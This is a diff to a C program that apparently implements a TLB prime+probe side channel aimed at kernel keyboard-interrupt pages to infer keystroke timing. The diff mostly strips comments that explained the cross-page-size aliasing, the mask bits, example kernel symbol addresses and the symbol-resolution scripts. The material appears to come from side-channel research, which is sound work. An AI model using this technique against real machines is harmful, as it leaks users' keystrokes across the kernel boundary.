@@ -24,31 +24,13 @@
 #define MASK_31_12      0xFFFFF000UL
 
 /*
- * Multi-slot prime+probe targeting several kernel pages on the keyboard
- * interrupt path simultaneously. Latency is stored RAW, per slot per round:
- * this program does not decide what a detection is. The detector lives in
- * python/plot_keydrown.py -- a per-slot band relative to that slot's own p10,
- * with a vote across slots -- so a capture can be re-scored offline with any
- * band or vote. The argv threshold only fills the count_above column.
+ * Record raw per-slot latency for offline analysis.
  *
- * For each slot we use the OPPOSITE userspace page size from the kernel target:
- *   kernel 2MB page   ->   user probe with 4KB page  (cross-size alias via L2 STLB)
- *   kernel 4KB page   ->   user probe with 2MB page  (cross-size alias via L2 STLB)
- *
- * Per round, per slot:
- *   prime x N_REPS  ->   wait (gap_ms)   ->   probe x N_REPS (single fence bracket,
- *                                                            sum cyc reported)
- *
- * targets file format (one slot per line; '#' for comment, blanks skipped):
+ * Targets file format (one slot per line):
  *      ADDR  PAGE_SIZE  NAME  [MATCH_BITS]  [THRESHOLD]
- * PAGE_SIZE is the KERNEL side; the probe maps the opposite. Trailing fields
- * default to 21 (broad VA[31:21]) and 0 (inherit argv), which is what
- * run_keystroke.sh emits:
- *      0xffffffff99812f60  2MB  input_max_code   21  0
- *      0xffffffff9a80b768  2MB  kbd              21  0
- * Generate it with lib/resolve_syms.sh (kallsyms + pgsize.ko -> out/resolved.tsv).
+ * Optional fields default to 21 and 0.
  */
-#define N_REPS          1                  /* prime x1 / probe x1 per slot — single load probe */
+#define N_REPS          1
 #define MAX_SLOTS       32
 #define MAX_NAME        48
 
@@ -57,13 +39,10 @@
 #define MAX_EVENTS      (1 << 23)          /* one event per prime+probe round  */
 #define HIST_MAX        2048               /* per-slot stats histogram cap (cyc) */
 
-/* Keyboard hardirq to steer onto the probe core. Default -1 = "do not touch an
- * IRQ here": lib/pin_kbd_core.sh already did it, discovering the IRQ from
- * /proc/bus/input/devices instead of hardcoding a number that differs per host. */
+/* -1 leaves IRQ affinity unchanged. */
 #define DEFAULT_KBD_IRQ (-1)
-#define DEFAULT_GAP_MS  0.05               /* fractional ms; 0.05 -> ~20 kHz    */
-#define DEFAULT_THRESH  120                /* count_above cutoff (cyc), not the
-                                              detector -- see the header       */
+#define DEFAULT_GAP_MS  0.05               /* ms */
+#define DEFAULT_THRESH  120                /* count_above cutoff (TSC ticks) */
 #define DEFAULT_TARGETS "out/targets_kbd.txt"
 
 struct slot {
@@ -71,12 +50,8 @@ struct slot {
     uintptr_t target_page_sz;          /* 4KB or 2MB on the kernel side       */
     uintptr_t probe_va;
     uintptr_t probe_page_sz;           /* OPPOSITE of target_page_sz          */
-    int       match_bits;              /* 21 = VA[31:21]-only (mismatched lo,
-                                          fires on any access in the 2MB);
-                                          12 = VA[31:12] matched (fires on
-                                          exact 4KB access only)            */
-    uint32_t  threshold;               /* per-slot threshold (cyc); 0 = use
-                                          global threshold from argv         */
+    int       match_bits;
+    uint32_t  threshold;               /* 0 inherits the global cutoff */
     void     *probe_ptr;
     char      name[MAX_NAME];
 };
@@ -110,9 +85,7 @@ static uint64_t calibrate_tsc_hz(void)
     return (uint64_t)((double)(t1 - t0) / sec);
 }
 
-/* Single fence bracket, N back-to-back loads to the SAME address.  Returns the
- * total cycle count -- a miss on the first load adds the page-walk penalty to
- * the sum; the subsequent N-1 loads see hits (entry reloaded). */
+/* Time N loads in a single fence bracket. */
 static inline __attribute__((always_inline))
 uint32_t timed_load_n_same(volatile void *p, int n)
 {
@@ -275,48 +248,17 @@ static int init_probes(void)
     for (int i = 0; i < g_n_slots; i++) {
         struct slot *s = &g_slots[i];
 
-        /* Probe VA: lives in a distinct userspace region per slot
-         * (different VA[47:32]) so slots never collide with each other.
-         * L0 dTLB indexes at 4KB granularity by (VA[31:21], VA[20:12]).
-         *
-         * Per-slot mask (match_bits):
-         *   21  -> VA[31:21] only.  Probe lands at VA[20:12]=0; almost always
-         *          mismatched against kernel access lo bits.  In single-A
-         *          form (one primed probe per 2MB), mismatched still fires
-         *          with ~+10 cyc, so this captures *any* kernel access in
-         *          the 2MB region (broad detector).  Use for symbols whose
-         *          exact 4KB you don't trust (kallsyms addr vs. actual touch).
-         *
-         *   12  -> VA[31:12] matched.  Probe shares exact 4KB with target.
-         *          Fires only when the kernel accesses *that* 4KB. Finer than
-         *          the 2MB-granular apparatus this artifact ships, and only
-         *          usable for a target whose exact 4KB page is known to be the
-         *          one touched.
-         *
-         * 2MB user probes (kernel 4KB targets) always use VA[31:21] because
-         * the user page itself spans all VA[20:12]. */
         uintptr_t probe_mask;
         if (s->probe_page_sz == PAGE_2MB) {
             probe_mask = MASK_31_21;
         } else {
             probe_mask = (s->match_bits == 12) ? MASK_31_12 : MASK_31_21;
         }
-        /* Region comes from the TARGET page, not the slot index.  With an
-         * index-derived region, adding / removing / reordering a slot moves the
-         * probe VA of every slot after it, and a slot's behaviour depends on its
-         * probe VA -- so any per-slot screening (e.g. keystroke-vs-timer-tick
-         * response) silently stops applying.  Keying on the target instead means
-         * a symbol always gets the same probe VA for a given match_bits. */
+        /* Keep slot addresses stable across target-list edits. */
         uintptr_t region = 0x6UL + ((s->target_va >> 12) & 0x3FUL);
         s->probe_va = (region << 32) | (s->target_va & probe_mask);
 
-        /* The index-derived scheme could never collide; this one can.  probe_va's
-         * low bits are (target_va & probe_mask) and every kernel-image symbol
-         * shares VA[63:32], so two slots collide exactly when they resolve to the
-         * same masked target page.  Such slots would share one predictor entry
-         * and carry the same signal anyway, and because the mapping below uses
-         * MAP_FIXED the second mmap would silently replace the first rather than
-         * fail -- two slots probing one page while the banner shows two.  Refuse. */
+        /* Reject duplicate addresses before MAP_FIXED can replace a mapping. */
         for (int j = 0; j < i; j++) {
             if (g_slots[j].probe_va == s->probe_va) {
                 fprintf(stderr,
@@ -375,8 +317,6 @@ int main(int argc, char *argv[])
 
     g_n_slots = load_targets(targets);
     if (g_n_slots < 0) {
-        /* No silent fallback: probing a bogus hardcoded VA could fabricate a
-         * "signal". Refuse to run instead. */
         fprintf(stderr, "[targets]  ERROR: cannot open %s (%s)\n"
                 "           needs an explicit targets file (run "
                 "sudo ./lib/resolve_syms.sh). Refusing to run on a fallback "
@@ -450,10 +390,7 @@ int main(int argc, char *argv[])
         uint64_t prime_tsc = __rdtsc();
         busy_wait_cycles(gap_cyc);
 
-        /* PROBE: each slot, N_REPS loads inside a single fence bracket.
-         * count_above uses per-slot threshold if set in targets.txt, else
-         * falls back to the global threshold from argv. Raw lat is stored
-         * unfiltered so the CSV can be re-analyzed offline with any threshold. */
+        /* Store raw latency for each slot. */
         uint32_t lat[MAX_SLOTS];
         uint8_t  count_above = 0;
         for (int i = 0; i < g_n_slots; i++) {
